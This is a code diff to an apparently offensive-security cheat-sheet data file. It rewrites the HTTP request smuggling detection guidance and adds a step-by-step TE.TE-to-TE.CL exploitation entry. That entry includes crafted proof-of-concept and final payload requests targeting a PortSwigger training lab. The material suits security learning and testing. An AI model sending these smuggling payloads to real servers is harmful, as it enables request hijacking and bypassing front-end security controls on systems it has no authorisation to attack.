@@ -195,12 +195,12 @@ Host Header Attacks Checklist
 Connection state attacks exploit the fact that a reverse proxy/front-end only validates the **first request** on a TCP connection.
  
 ##### END CHECKS`
-},
+            },
             {
                 title: "'HTTP request smuggling' attack",
                 explanation: "HTTP request smuggling is a technique for interfering with the way a web site processes sequences of HTTP requests that are received from one or more users.",
                 language: "language-markdown",
-                command: "HTTP request smuggling # checks, http/ 1.1",
+                command: "HTTP request smuggling # detection, http/ 1.1",
                 command_variation: `##### REFERENCE:
 https://portswigger.net/web-security/request-smuggling#what-is-http-request-smuggling
  
@@ -217,40 +217,29 @@ should always be complete, whereas the back-end request can be smuggled (incompl
 - ensure that the "Update Content-Length" option is unchecked (update within burp)
 
 ##### -  1. START identifying HTTP request smuggling vulnerabilities
-**A. Finding CL.TE vulnerabilities:**
-_What is happening here?_
-The front-end server will process the request body as being 4 bytes long (up to the end of the line containing A), but the back-end server will process the request body as using chunked encoding, and so will wait for the next chunk after processing the first chunk of length 1, which is not sent until after a delay of 10 seconds.
+> Detect
+|--Request: 
+|\tContent-Length:6
+|\tTransfer-Encoding: chunked
+|\t \\r\\n
+|\t 3\\r\\n
+|\t abc\\r\\n
+|\t X\\r\\n
+|\t|--response (backend)\t\t----->\tCL.CL
+|\t|--reject (frontend)\t\t----->\tTE.CL OR TE.TE
+|\t|--timeout (backend)\t\t----->\tCL.TE
 
-_In short_
-If an application is vulnerable to the CL.TE variant of request smuggling, then sending a request like the following will often cause a time delay:
-
-\`\`\`
-POST / HTTP/1.1
-Host: vulnerable-website.com
-Transfer-Encoding: chunked
-Content-Length: 4
-
-1\\r\\n
-A\\r\\n
-X
-\`\`\`
-**B. Finding TE.CL vulnerabilities:**
-_What is happening here?_
-Since the front-end server uses the Transfer-Encoding header, it will forward only part of this request, omitting the X. The back-end server uses the Content-Length header, expects more content in the message body, and waits for the remaining content to arrive. This will cause an observable time delay. 
-
-_In short_
-If an application is vulnerable to the TE.CL variant of request smuggling, then sending a request like the following will often cause a time delay:
-
-\`\`\`
-POST / HTTP/1.1
-Host: vulnerable-website.com
-Transfer-Encoding: chunked
-Content-Length: 6
-
-0
-
-X
-\`\`\`
+> Detect
+|--Request: 
+|\tContent-Length:6
+|\tTransfer-Encoding: chunked
+|\t \\r\\n
+|\t 0\\r\\n
+|\t \\r\\n
+|\t X
+|\t|--response (backend)\t\t\t------>\tCL.CL OR TE.TE
+|\t|--timeout (backend)\t\t\t------>\tTE.CL
+|\t|--socket poison (backend)\t------>\tCL.TE
 
 ##### - END identifying HTTP request smuggling vulnerabilities
 
@@ -383,7 +372,118 @@ Transfer-Encoding
 \`\`\` 
 
 ##### - END EXAMPLES`
-},
+            },
+            {
+                title: "'HTTP request smuggling' attack - TE.TE > TE.CL",
+                explanation: "Use 'HTTP' request smuggling to exploit a TE.TE vulnerability",
+                language: "language-markdown",
+                command: "HTTP request smuggling # TE.TE exploitation, http/ 1.1",
+                command_variation: `##### REQUIREMENTS:
+- Front-end and back-end both support \`Transfer-Encoding\`, but one rejects obfuscated TE headers and falls back to \`Content-Length\`.
+ 
+##### REFERENCE:
+- https://portswigger.net/web-security/request-smuggling/lab-obfuscating-te-header
+ 
+##### DESCRIPTION:
+By sending a duplicate \`Transfer-Encoding\` header where one is obfuscated (\`x\`), the back-end rejects chunked encoding and falls back to \`Content-Length\`. The front-end still processes chunked. This mismatch = **TE.CL** smuggling.
+ 
+\`\`\`
+TE.TE ---> TE.CL (via obfuscation)
+ 
+Front-end\t\t\t\t\t\t\tBack-end
+|\t\t\t\t\t\t\t\t\t|
+|\tTransfer-Encoding: chunked\t[Y]\t|\tTransfer-Encoding: chunked\t[Y]
+|\tTransfer-Encoding: x\t[X]\t\t\t|\tTransfer-Encoding: x\t[X]
+|\t\t\t\t\t\t\t\t\t|
+|\tUses: Transfer-Encoding\t\t\t|\tFalls back to: Content-Length
+\`\`\`
+##### START EXPLOITATION
+**1. Proof of concept**
+ 
+\`\`\`http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 3
+Transfer-Encoding: chunked
+Transfer-Encoding: x
+\\r\\n
+1\\r\\n
+G\\r\\n
+0\\r\\n
+\\r\\n
+\`\`\`
+\`\`\`
+Front-end (chunked)\t\t\t\t\tBack-end (Content-Length: 3)
+|\t\t\t\t\t\t\t\t\t|
+|\tchunk "1" -> reads "G"\t\t\t\t|\treads 3 bytes: "1\\r\\n"
+|\tchunk "0" -> end\t\t\t\t\t|\tleftover in buffer: "G\\r\\n0\\r\\n\\r\\n"
+|\t\t\t\t\t\t\t\t\t|
+|\t\t\t\t\t\t\t\t\t|\tnext request starts with "G"
+|\t\t\t\t\t\t\t\t\t|\t--> "Unrecognized method G0POST"
+\`\`\`
+**2. - Build the smuggled request**
+\`\`\`
+A.\tCalculate smuggled body Content-Length
+|
+|\tbody = 10 bytes + 1 byte = 11 bytes for the Content-Length (captures start of next request)
+
+\\r\\n
+x=1\\r\\n
+0\\r\\n
+\\r\\n
+
+B.\tCalculate chunk size (hex)
+|
+|\tselect everything from GPOST up to and including x=1 which equals 92 bytes --> 0x5c
+
+GPOST / HTTP/1.1\\r\\n
+Content-Type: application/x-www-form-urlencoded\\r\\n
+Content-Length: 11\\r\\n
+\\r\\n
+x=1
+
+C.\tSet outer Content-Length (first POST request) above the GPOST
+|
+<...>
+Content-Length: 4
+Transfer-Encoding: chunked
+Transfer-Encoding: x
+
+5c
+GPOST
+<...>
+\`\`\`
+**3. - Final payload**
+\`\`\`http
+POST / HTTP/1.1
+Host: 0ab9001b0350b9c680a6f312009b00e5.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+Transfer-Encoding: x
+\\r\\n
+5c\\r\\n
+GPOST / HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 11
+\\r\\n
+x=1\\r\\n
+0\\r\\n
+\\r\\n
+\`\`\`
+\`\`\`
+Front-end (chunked)\t\t\t\t\tBack-end (Content-Length: 4)
+|\t\t\t\t\t\t\t\t\t|
+|\tchunk "5c" -> reads 92 bytes\t\t|\treads 4 bytes: "5c\\r\\n"
+|\tchunk "0" -> end\t\t\t\t\t|\tleftover: "GPOST / HTTP/1.1..."
+|\tforwards all to back-end\t\t\t|\tparses leftover as NEW request
+|\t\t\t\t\t\t\t\t\t|
+|\t\t\t\t\t\t\t\t\t|\t--> "Unrecognized method GPOST"
+\`\`\`
+##### END EXPLOITATION`
+            },
+
             // {
             //     title: "'<...>' attack",
             //     explanation: "Use '' to ...",
